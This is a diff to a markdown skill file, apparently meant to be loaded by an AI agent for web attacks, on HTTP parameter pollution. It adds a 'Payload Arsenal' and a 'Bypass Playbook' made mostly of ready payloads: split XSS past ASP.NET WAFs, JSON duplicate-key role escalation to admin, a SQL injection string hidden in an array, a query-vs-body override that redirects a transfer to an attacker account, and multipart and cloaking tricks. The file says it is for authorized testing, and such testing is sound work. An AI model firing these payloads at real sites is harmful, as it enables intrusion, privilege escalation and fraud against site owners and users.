@@ -1,7 +1,7 @@
 ---
 name: godmode-parameter-pollution
-description: "HTTP Parameter Pollution (HPP) and parameter/parser-discrepancy abuse for authorized web testing: exploit server-specific handling of duplicate query/body parameters (first-wins, last-wins, comma-join, array), ASP.NET comma-concatenation to split payloads past a WAF, JSON duplicate-key and array/type-confusion pollution, multipart boundary discrepancies, and parameter cloaking for cache/auth/logic bypass. Covers per-framework parsing tables, WAF evasion by splitting a signature across polluted params, and tooling. Load when a request has duplicable parameters, when a WAF blocks a clean payload, when front-end and back-end may parse params differently, or when testing auth/logic that trusts a single parameter value."
-version: "1.0.0"
+description: "HTTP Parameter Pollution (HPP) and parameter/parser-discrepancy abuse for authorized web testing: exploit server-specific handling of duplicate query/body parameters (first-wins, last-wins, comma-join, array), ASP.NET comma-concatenation to split payloads past a WAF, JSON duplicate-key and array/type-confusion pollution, multipart boundary discrepancies (WAFFLED), and parameter cloaking for cache/auth/logic bypass. Covers per-framework parsing tables, WAF evasion by splitting a signature across polluted params, and tooling (Param Miner, bypass-level counts). Load when a request has duplicable parameters, when a WAF blocks a clean payload, when front-end and back-end may parse params differently, or when testing auth/logic that trusts a single parameter value. Companion arsenal.md (per-stack pollution set) and bypasses.md (parser-differential tree)."
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application / API parameter parsing"
@@ -188,22 +188,64 @@ HPP is a delivery mechanism: split SQLi / XSS / command payloads across duplicat
 
 ---
 
+## Payload Arsenal
+
+Curated per-stack pollution set. The **full arsenal** — every framework's split/override syntax, the JSON duplicate-key/type-confusion catalogue, multipart-boundary smuggling variants (WAFFLED), cloaking delimiters per stack, and worked split-SQLi/split-XSS payloads — is in [`arsenal.md`](arsenal.md).
+
+```text
+# Resolve the stack's duplicate behavior first:
+?p=a&p=b   ->  a        (first-wins: JSP/Tomcat, Spring getParameter, Flask .get, Go FormValue)
+?p=a&p=b   ->  b        (last-wins:  PHP/Apache, Django GET[], Rails/Rack)
+?p=a&p=b   ->  a,b      (comma-join: ASP.NET/IIS)  => payload SPLITTING available
+?p=a&p=b   ->  [a,b]    (array:      Express/qs)    => array/type confusion
+
+# ASP.NET comma-join JS-injection split (each fragment benign; ASP.NET rebuilds 1',alert(document.domain),'2):
+?q=1'&q=alert(document.domain)&q='2
+
+# JSON duplicate-key & type/array confusion (WAF and app may pick different keys):
+{"role":"user","role":"admin"}            {"amount":1,"amount":1000000}
+{"username":"admin","username":["admin","x"]}   {"filter":["active","' OR 1=1-- -"]}
+
+# query-vs-body override (server trusts one location, WAF inspects the other):
+POST /transfer?account=victim    body: account=attacker&amount=1
+
+# parameter cloaking (delimiter the cache/front-end ignores, back-end parses):
+/path?utm=1;malicious=payload            ?a=1&b=2%26c=3           ?p[]=admin
+```
+
+---
+
 ## Current Techniques & Recent CVEs
 
 | Date | Technique / research | Applies to | Notes / Source |
 |---|---|---|---|
-| 2025-09 | **ASP.NET comma-join JS-injection split** — bypass strict WAFs by splitting a script across duplicate query params | ASP.NET / classic ASP behind WAFs | Ethiack; ~17.6% → ~70.6% bypass uplift |
-| 2025-03 | **Parser-discrepancy bypasses** in JSON / multipart / XML (WAFFLED) | AWS, Azure, Cloud Armor, Cloudflare, ModSecurity | 1,207 confirmed bypasses; mitigation = RFC-strict normalization |
-| ongoing | **JSON duplicate-key & array/type confusion** | APIs where WAF and app parse JSON differently | first-vs-last key selection divergence |
-| ongoing | **Parameter cloaking** (`;`/extra delimiters) | Rails/Rack, caches | combine with cache poisoning |
+| 2025-09 | **ASP.NET comma-join JS-injection split** — bypass strict WAFs by splitting a script across duplicate query params | ASP.NET / classic ASP behind WAFs | Ethiack; ~17.6% → ~70.6% bypass uplift; AWS WAF, F5 and Cyber Security Cloud reportedly failed in all scenarios |
+| 2025-03 | **Parser-discrepancy bypasses** in JSON / multipart / XML (WAFFLED) | AWS, Azure, Cloud Armor, Cloudflare, ModSecurity | 1,207 confirmed bypasses via body-content-type/boundary manipulation; mitigation = RFC-strict normalization |
+| ongoing | **JSON duplicate-key & array/type confusion** | APIs where WAF and app parse JSON differently | first-vs-last key selection divergence; scalar-vs-array coercion |
+| ongoing | **Parameter cloaking** (`;`/extra delimiters) | Rails/Rack, caches | combine with cache poisoning (`godmode-web-cache-poisoning`) |
+| ongoing | **Multipart boundary / `Content-Disposition` smuggling** — duplicate part names, odd boundaries, nested `charset`/boundary so the WAF skips the real part | multipart APIs behind signature WAFs | WAFFLED (arXiv:2503.10846) |
 
-HPP itself is a technique, not a CVE; most catalogued CVEs are specific products inheriting a parser quirk — verify any CVE against its advisory.
+HPP itself is a technique, not a CVE; most catalogued CVEs are specific products inheriting a parser quirk — verify any CVE against its advisory. The 2025 research (Ethiack autonomous-hackbot run + WAFFLED academic study) confirms parser discrepancies now defeat major commercial WAFs at scale — fingerprint the specific WAF **and** back-end parser, because a split that beats one stack is inert on another.
 
 ---
 
-## WAF / Filter / Defense Bypass
+## Bypass Playbook
 
-This skill *is* a WAF-bypass primitive. The core idea: make the WAF and the application disagree about the request so the malicious value is only ever assembled *after* inspection. Combine with encoding/normalization and chunked tricks in `godmode-waf-bypass`, and with JSON-wrapping SQLi (`godmode-sqli`). Always fingerprint the specific WAF and back-end parser — pollution that bypasses one stack is inert on another.
+This skill *is* a WAF-bypass primitive. The core idea: make the WAF and the application disagree about the request so the malicious value is only ever assembled *after* inspection. The **full tree** — every parser-differential class (query/body precedence, duplicate-param resolution, JSON key selection, multipart boundary, content-type confusion) mapped to the WAF+stack combo it defeats and the observable it leaves — is in [`bypasses.md`](bypasses.md).
+
+```text
+# Core differentials, from easiest to most exotic:
+split across duplicates (ASP.NET comma-join)   ?q=1'&q=alert(document.domain)&q='2
+first/last-wins WAF-vs-app mismatch            malicious in the copy the WAF ignores
+query overrides body (or vice versa)           POST /x?p=clean  body: p=<payload>
+JSON duplicate key (WAF reads first, app last) {"p":"clean","p":"<payload>"}
+JSON scalar->array coercion                    {"p":["clean","<payload>"]}
+multipart duplicate Content-Disposition name   two parts named "p"; WAF inspects one, app takes other
+content-type confusion                         send JSON where WAF models form bodies, or vice versa
+cloaking delimiter                             ?utm=1;p=<payload>  (Rails/Rack ';')
+```
+
+Combine with encoding/normalization and chunked tricks in `godmode-waf-bypass`, and with JSON-wrapping SQLi (`godmode-sqli`). Always fingerprint the specific WAF and back-end parser — pollution that bypasses one stack is inert on another.
 
 ---
 
